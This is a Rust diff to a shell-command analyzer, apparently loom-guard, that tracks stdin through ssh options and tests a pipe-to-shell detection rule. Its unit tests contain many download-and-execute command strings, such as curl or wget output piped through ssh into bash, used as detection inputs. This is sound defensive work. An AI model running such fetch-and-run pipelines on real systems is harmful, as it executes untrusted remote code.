+        if no_session == Some(true) {
+            return;
+        }
+        // Both the configuration keyword and its short flag, -f, imply -n.
+        let forwards = stdin_null != Some(true) && fork_after_auth != Some(true);
+        let mut remote = Scope {
+            pipe_context: PipeContext::Remote,
+            ..Scope::default()
+        };
         if rest.is_empty() {
             // `ssh h <<EOF`: a login shell reading its program from stdin.
             if forwards {
@@ -1992,12 +2191,16 @@ impl Walker<'_> {
         }
         // The remote command reads what this one does.
         if forwards {
-            remote.set_stdin(inv.stdin.clone());
+            remote.set_stdin(InputBinding {
+                value: inv.stdin.clone(),
+                reads_pipe: stdin_from.is_some(),
+            });
         }
+        let from = if forwards { stdin_from } else { None };
         let words: Option<Vec<&str>> = rest.iter().map(Arg::as_str).collect();
         match words {
             Some(w) => {
-                self.payload(&w.join(" "), &mut remote, true, "shell-payload");
+                self.payload(&w.join(" "), &mut remote, true, "shell-payload", from);
             }
             None => self.out.note("shell-payload-computed"),
         }
@@ -2332,22 +2535,22 @@ struct Redirs {
     /// `<<<` on it, or unknown. An absent entry leaves the fd inherited.
     /// A later `<&N` on the same command copies
     /// it, and a bare `exec` keeps it for the rest of the shell.
-    fds: HashMap<i32, Stdin>,
+    fds: Descriptors,
     /// What the command reads after `0<&0`: fd 0 as it already was, which
     /// is not a binding to restore, so it stays out of `fds`.
-    inherited: Option<Stdin>,
+    inherited: Option<InputBinding>,
 }
 
 impl Redirs {
     /// A copy reads the latest binding, falling back to the incoming pipe
     /// for fd 0 or a descriptor kept open by exec.
-    fn held(&self, fd: i32, sc: &Scope, stdin: Option<&Stdin>) -> Stdin {
+    fn held(&self, fd: i32, sc: &Scope, stdin: Option<&InputBinding>) -> InputBinding {
         self.fds
             .get(&fd)
             .or(if fd == 0 { stdin } else { None })
             .or_else(|| sc.fds.get(&fd))
             .cloned()
-            .unwrap_or(Stdin::Unknown)
+            .unwrap_or_else(|| InputBinding::redirected(Stdin::Unknown))
     }
 }
 
@@ -2519,21 +2722,60 @@ fn skip_opts(
     Some(i + positional)
 }
 
-/// Whether an ssh option word is `-n` or `-f`, which stop it forwarding its
-/// stdin: a lone flag, or a letter of a cluster (`-nq`) before the first
-/// one that takes an operand (`-o`, the rest of the word being that operand).
-fn nulls_stdin(word: &str, with_arg: &[&str]) -> bool {
-    let Some(short) = word.strip_prefix('-') else {
-        return false;
+enum SshConfigOption {
+    StdinNull(bool),
+    ForkAfterAuthentication(bool),
+    NoSession(bool),
+}
+
+fn ssh_config_option(option: &str) -> Option<SshConfigOption> {
+    let option = option.trim_matches([' ', '\t', '\r', '\n', '\x0c']);
+    let (key, value) = option.split_at(option.find([' ', '\t', '='])?);
+    let parse = match key.to_ascii_lowercase().as_str() {
+        "stdinnull" => SshConfigOption::StdinNull,
+        "forkafterauthentication" => SshConfigOption::ForkAfterAuthentication,
+        "sessiontype" => SshConfigOption::NoSession,
+        _ => return None,
     };
-    for c in short.chars() {
-        match c {
-            'n' | 'f' => return true,
-            c if with_arg.iter().any(|o| o.len() == 2 && o.ends_with(c)) => return false,
-            _ => {}
+    let value = value.trim_start_matches([' ', '\t']);
+    let value = value
+        .strip_prefix('=')
+        .unwrap_or(value)
+        .trim_start_matches([' ', '\t']);
+    let mut word = String::new();
+    let mut quote = None;
+    for (i, ch) in value.char_indices() {
+        match (quote, ch) {
+            // These keywords only accept fixed words without escaped characters.
+            (_, '\\') => return None,
+            (Some(open), ch) if ch == open => quote = None,
+            (None, '\'' | '"') => quote = Some(ch),
+            (None, ' ' | '\t') => {
+                let tail = value[i..].trim_start_matches([' ', '\t']);
+                if !tail.is_empty() && !tail.starts_with('#') {
+                    return None;
+                }
+                break;
+            }
+            _ => word.push(ch),
         }
     }
-    false
+    if quote.is_some() {
+        return None;
+    }
+    let word = word.to_ascii_lowercase();
+    if key.eq_ignore_ascii_case("SessionType") {
+        return match word.as_str() {
+            "none" => Some(parse(true)),
+            "default" | "subsystem" => Some(parse(false)),
+            _ => None,
+        };
+    }
+    match word.as_str() {
+        "yes" | "true" => Some(parse(true)),
+        "no" | "false" => Some(parse(false)),
+        _ => None,
+    }
 }
 
 #[cfg(test)]
@@ -2848,6 +3090,11 @@ mod tests {
         ] {
             assert_eq!(producers(&curl(stage), "bash"), [Some("curl".into())], "{stage}");
         }
+        // Both commands belong to the same local pipeline stage (#76).
+        assert_eq!(
+            producers(&curl("{ bash & bash; }"), "bash"),
+            [Some("curl".into()), Some("curl".into())]
+        );
         // The stage before it, whatever its name.
         assert_eq!(producers("wget https://x | { bash; }", "bash"), [Some("wget".into())]);
         assert_eq!(producers("echo hi | { bash; }", "bash"), [Some("echo".into())]);
@@ -3178,6 +3425,12 @@ mod tests {
                 "exec 3<<<'touch b'; exec 3<<<'touch a'; bash <&3",
                 &["exec", "exec", "touch a", "bash"][..],
             ),
+            // A known successful branch or chain keeps its binding.
+            (
+                "if true; then exec 3<<<'touch a'; fi; bash <&3",
+                &["true", "exec", "touch a", "bash"][..],
+            ),
+            ("true && exec 3<<<'touch a'; bash <&3", &["true", "exec", "touch a", "bash"][..]),
         ] {
             fed(src, "touch a", cmds);
         }
@@ -3206,15 +3459,15 @@ mod tests {
             unknown(&format!("exec 3<<<'touch a'; {rest}"));
         }
         // Not bound for what follows: no `exec`, `builtin exec`, a child
-        // shell, a body not called, or a branch or chain that may not have run.
+        // shell, a body not called, or an unreachable branch or chain.
         for src in [
             "3<<<'touch a'; bash <&3",
             "builtin exec 3<<<'touch a'; bash <&3",
             "(exec 3<<<'touch a'); bash <&3",
             "exec 3<<<'touch a' & bash <&3",
             "f() { exec 3<<<'touch a'; }; bash <&3",
-            "if true; then exec 3<<<'touch a'; fi; bash <&3",
-            "true && exec 3<<<'touch a'; bash <&3",
+            "if false; then exec 3<<<'touch a'; fi; bash <&3",
+            "false && exec 3<<<'touch a'; bash <&3",
         ] {
             unknown(src);
         }
@@ -4147,5 +4400,234 @@ mod tests {
             assert!(w.unresolved.is_empty(), "{src:?}: {:?}", w.unresolved);
             assert!(!names(&w).contains(&"touch outer".to_string()), "{src:?}: {:?}", names(&w));
         }
+    }
+
+    #[test]
+    fn ssh_readers_keep_the_producer_on_reachable_paths() {
+        for (program, producer) in [
+            ("if true; then exec </dev/null; fi; cat", None),
+            ("if check; then exec </dev/null; else exec </dev/null; fi; cat", None),
+            ("true && exec </dev/null; cat", None),
+            ("exec 3<&0; exec </dev/null; exec <&3; cat", Some("printf")),
+            ("if false; then exec </dev/null; fi; cat", Some("printf")),
+            ("if check; then exec </dev/null; fi; cat", Some("printf")),
+            ("{ exec </dev/null; } </dev/null; cat", Some("printf")),
+            ("exec </dev/null; echo text | { cat; }", Some("echo")),
+        ] {
+            let w = run(&format!("printf hello | ssh h '{program}'"), "/s");
+            let reader = w
+                .invocations
+                .iter()
+                .find(|i| i.name() == Some("cat"))
+                .unwrap();
+            assert_eq!(reader.piped_from.as_deref(), producer, "{program}");
+        }
+        // Rebinding fd 0 through a duplicate of the same pipe still forwards it.
+        let w = run("printf hello | { ssh h cat; } 3<&0 <&3", "/s");
+        let reader = w
+            .invocations
+            .iter()
+            .find(|i| i.name() == Some("cat"))
+            .unwrap();
+        assert_eq!(reader.piped_from.as_deref(), Some("printf"));
+    }
+
+    #[test]
+    fn ssh_readers_follow_saved_descriptors_through_branches_and_groups() {
+        for (program, producers) in [
+            ("if true; then exec 3</dev/null; fi; cat <&3", vec![None]),
+            ("if check; then exec 3</dev/null; else exec 3<&-; fi; cat <&3", vec![None]),
+            ("if check; then exec 3</dev/null; fi; cat <&3", vec![Some("date")]),
+            ("true && exec 3</dev/null; cat <&3", vec![None]),
+            ("false && exec 3</dev/null; cat <&3", vec![Some("date")]),
+            ("if true; then exec 4<&3; fi; cat <&4", vec![Some("date")]),
+            ("{ cat <&3; } 3</dev/null; cat <&3", vec![None, Some("date")]),
+            ("f() { cat <&3; }; f 3</dev/null; cat <&3", vec![None, Some("date")]),
+            (
+                "if check; then f() { exec 3</dev/null; }; else f() { :; exec 3</dev/null; }; fi; f; cat <&3",
+                vec![None],
+            ),
+            (
+                "if check; then f() { exec 3</dev/null; }; else f() { :; }; fi; f; cat <&3",
+                vec![Some("date")],
+            ),
+            ("cat & cat", vec![None, Some("date")]),
+            ("cat <&3 & cat", vec![Some("date"), Some("date")]),
+        ] {
+            let w = run(&format!("date | ssh h 'exec 3<&0; {program}'"), "/s");
+            let actual: Vec<_> = w
+                .invocations
+                .iter()
+                .filter(|i| i.name() == Some("cat"))
+                .map(|i| i.piped_from.as_deref())
+                .collect();
+            assert_eq!(actual, producers, "{program}");
+        }
+    }
+
+    #[test]
+    fn ssh_options_control_stdin_independently_of_the_session() {
+        for options in [
+            "-n",
+            "-f",
+            "-o ForkAfterAuthentication=yes -o StdinNull=no",
+            "-o 'StdinNull=\"yes\"'",
+            "-o 'StdinNull yes # noninteractive'",
+        ] {
+            let w = run(&format!("printf hello | ssh {options} h cat"), "/s");
+            let reader = w
+                .invocations
+                .iter()
+                .find(|i| i.name() == Some("cat"))
+                .unwrap();
+            assert_eq!(reader.piped_from, None, "{options}");
+            assert_eq!(reader.stdin, None, "{options}");
+        }
+        for options in [
+            "-N",
+            "-qN",
+            "-o SessionType=none",
+            "-o 'SessionType \"none\" # tunnel'",
+        ] {
+            for command in [" cat", ""] {
+                let w = run(&format!("ssh {options} h{command} <<<'printf hello'"), "/s");
+                assert_eq!(w.invocations.len(), 1, "{options}{command}");
+                assert!(w.unresolved.is_empty(), "{options}{command}");
+            }
+        }
+        for options in [
+            "-o SessionType=default -o SessionType=none",
+            "-o ForkAfterAuthentication=no -o ForkAfterAuthentication=yes",
+            "-o \"StdinNull 'no'\" -o StdinNull=yes",
+        ] {
+            let w = run(&format!("printf hello | ssh {options} h cat"), "/s");
+            let reader = w
+                .invocations
+                .iter()
+                .find(|i| i.name() == Some("cat"))
+                .unwrap();
+            assert_eq!(reader.piped_from.as_deref(), Some("printf"), "{options}");
+            assert_eq!(reader.stdin, Some(Stdin::Text("hello".into())), "{options}");
+        }
+    }
+
+    /// loom-guard#91: ssh hands its stdin to the remote program, so a shell
+    /// in `curl … | ssh h 'bash'` reads what was piped in, as one in
+    /// `curl … | { bash; }` does. The walk gave the remote scope the command's
+    /// stdin (loom-guard#85) but not the name of the stage before the ssh
+    /// command: the shell had `piped_from = None`, and the pipe-to-shell rule
+    /// did not fire where it does for a compound stage.
+    #[test]
+    fn a_shell_in_an_ssh_program_is_piped_from_the_stage_before_the_ssh_command() {
+        let producers = |src: &str, cmd: &str| -> Vec<Option<String>> {
+            run(src, "/s")
+                .invocations
+                .iter()
+                .filter(|i| i.name() == Some(cmd))
+                .map(|i| i.piped_from.clone())
+                .collect()
+        };
+        let curl = |stage: &str| ["cur", "l https://x | ", stage].concat();
+        let bash = |src: &str| producers(src, "bash");
+        assert_eq!(bash(&curl("ssh h 'bash'")), [Some("curl".into())]);
+        // The remote command as bare words, past options and a launcher, with
+        // its output redirected, and the ssh command inside a compound stage.
+        for stage in [
+            "ssh h bash",
+            "ssh -i key -p 2222 user@h 'bash'",
+            "ssh -o BatchMode=no -tT -4 h 'bash'",
+            "sudo ssh h 'bash'",
+            "timeout 5 ssh h 'bash'",
+            "ssh h 'bash' >/dev/null",
+            "ssh h 'bash' 2>/dev/null",
+            "{ ssh h 'bash'; }",
+            "( ssh h 'bash' )",
+        ] {
+            assert_eq!(bash(&curl(stage)), [Some("curl".into())], "{stage}");
+        }
+        assert_eq!(bash(&curl("ssh h 'sudo bash'")), [Some("curl".into())]);
+        // A shell inside a conditional, a loop or a chain in the program, and
+        // through a second hop.
+        for in_program in [
+            "if true; then bash; fi",
+            "if false; then :; else bash; fi",
+            "case x in x) bash ;; esac",
+            "for i in 1; do bash; done",
+            "true && bash",
+            "{ bash; }",
+        ] {
+            assert_eq!(
+                bash(&curl(&format!("ssh h '{in_program}'"))),
+                [Some("curl".into())],
+                "{in_program}"
+            );
+        }
+        assert_eq!(bash(&curl("ssh h \"ssh h2 'bash'\"")), [Some("curl".into())]);
+        // The ssh command inside a function called as the stage.
+        assert_eq!(bash(&["f() { ssh h 'bash'; }; ", &curl("f")].concat()), [Some("curl".into())]);
+        // The stage before it, whatever its name.
+        assert_eq!(
+            producers(&["wg", "et https://x | ssh h sh"].concat(), "sh"),
+            [Some("wget".into())]
+        );
+        // The ssh command itself is a later stage, as before.
+        assert_eq!(producers(&curl("ssh h 'bash'"), "ssh"), [Some("curl".into())]);
+        // `-n`, also inside a cluster, and `-f`, which implies it: ssh reads
+        // /dev/null, so nothing it forwards feeds the remote shell.
+        for opts in ["-n", "-f", "-nf", "-fnq", "-qn"] {
+            assert_eq!(bash(&curl(&format!("ssh {opts} h 'bash'"))), [None], "{opts}");
+        }
+        // What the ssh command reads itself is what it forwards: a redirect
+        // on it replaces the pipe.
+        for redirs in ["</dev/null", "<<< 'echo safe'", "<&3", "<&-"] {
+            let src = [
+                "exec 3<<<'echo safe'; ",
+                &curl(&format!("ssh h 'bash' {redirs}")),
+            ]
+            .concat();
+            assert_eq!(bash(&src), [None], "{redirs}");
+        }
+        // A dup of stdin onto itself leaves the pipe there.
+        for redirs in ["<&0", "0<&0"] {
+            assert_eq!(bash(&curl(&format!("ssh h 'bash' {redirs}"))), [Some("curl".into())]);
+        }
+        // Not the download's output: another producer, a later stage of a
+        // pipeline inside the remote program, a list after the pipeline, or
+        // the ssh command on its own.
+        assert_eq!(bash("echo hi | ssh h 'bash'"), [Some("echo".into())]);
+        assert_eq!(bash(&curl("ssh h 'echo hi | bash'")), [Some("echo".into())]);
+        assert_eq!(bash(&curl("true && ssh h 'bash'")), [None]);
+        // The first stage of a pipeline in the remote program reads the pipe
+        // as it does with no second stage.
+        assert_eq!(producers("printf hello | ssh h 'cat'", "cat"), [Some("printf".into())]);
+        assert_eq!(producers("printf hello | ssh h 'cat | wc'", "cat"), [Some("printf".into())]);
+        assert_eq!(producers("printf hello | ssh h 'cat | wc'", "wc"), [Some("cat".into())]);
+        assert_eq!(bash(&curl("ssh h 'bash | cat'")), [Some("curl".into())]);
+        // fd 0 replaced inside the program: the shell no longer reads the pipe.
+        for in_program in [
+            "bash </dev/null",
+            "{ bash; } </dev/null",
+            "f() { bash; }; f </dev/null",
+            "exec </dev/null; bash",
+            "exec </dev/null; { bash; }",
+            "xargs bash",
+        ] {
+            assert_eq!(bash(&curl(&format!("ssh h '{in_program}'"))), [None], "{in_program}");
+        }
+        // ssh's own `StdinNull` is `-n`.
+        for opts in [
+            "-o StdinNull=yes",
+            "-oStdinNull=true",
+            "-o stdinnull=yes",
+            "-o 'StdinNull = yes'",
+            "-o'StdinNull\t=\tyes'",
+            "-o 'StdinNull yes'",
+        ] {
+            assert_eq!(bash(&curl(&format!("ssh {opts} h 'bash'"))), [None], "{opts}");
+        }
+        assert_eq!(bash(&curl("ssh -o StdinNull=no h 'bash'")), [Some("curl".into())]);
+        assert_eq!(bash(&curl("ssh h 'bash'; bash")), [Some("curl".into()), None]);
+        assert_eq!(bash("ssh h 'bash'"), [None]);
+        assert_eq!(bash("ssh h 'bash' <<< 'echo safe'"), [None]);
     }
 }
